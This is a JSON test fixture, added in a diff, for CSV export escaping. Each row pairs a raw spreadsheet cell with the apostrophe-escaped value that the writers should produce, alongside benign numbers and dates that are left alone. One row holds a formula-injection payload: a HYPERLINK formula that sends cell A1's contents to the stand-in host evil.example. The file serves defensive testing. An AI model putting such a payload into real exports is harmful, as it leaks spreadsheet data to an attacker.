@@ -1,0 +1,81 @@
+{
+ "_about": "What a spreadsheet would run, and what each writer puts in the file instead (POST-A-968). Read by apps/api/domain/spreadsheet_file.py and apps/web/lib/export/csv.ts.",
+ "cells": [
+  [
+   "=HYPERLINK(\"http://evil.example/?x=\"&A1,\"click\")",
+   "'=HYPERLINK(\"http://evil.example/?x=\"&A1,\"click\")"
+  ],
+  [
+   "=1+1",
+   "'=1+1"
+  ],
+  [
+   "+91 98200 12345",
+   "'+91 98200 12345"
+  ],
+  [
+   "-being cash paid",
+   "'-being cash paid"
+  ],
+  [
+   "@SUM(A1:A9)",
+   "'@SUM(A1:A9)"
+  ],
+  [
+   "\t=1+1",
+   "'\t=1+1"
+  ],
+  [
+   "\r=1+1",
+   "'\r=1+1"
+  ],
+  [
+   "-1250.00",
+   "-1250.00"
+  ],
+  [
+   "-12,34,567.50",
+   "-12,34,567.50"
+  ],
+  [
+   "+919820012345",
+   "+919820012345"
+  ],
+  [
+   "-5",
+   "-5"
+  ],
+  [
+   "-",
+   "-"
+  ],
+  [
+   "=",
+   "="
+  ],
+  [
+   "Acme Traders",
+   "Acme Traders"
+  ],
+  [
+   "18%",
+   "18%"
+  ],
+  [
+   "5-Oct-2026",
+   "5-Oct-2026"
+  ],
+  [
+   "",
+   ""
+  ],
+  [
+   "٣",
+   "٣"
+  ],
+  [
+   "-٣",
+   "'-٣"
+  ]
+ ]
+}
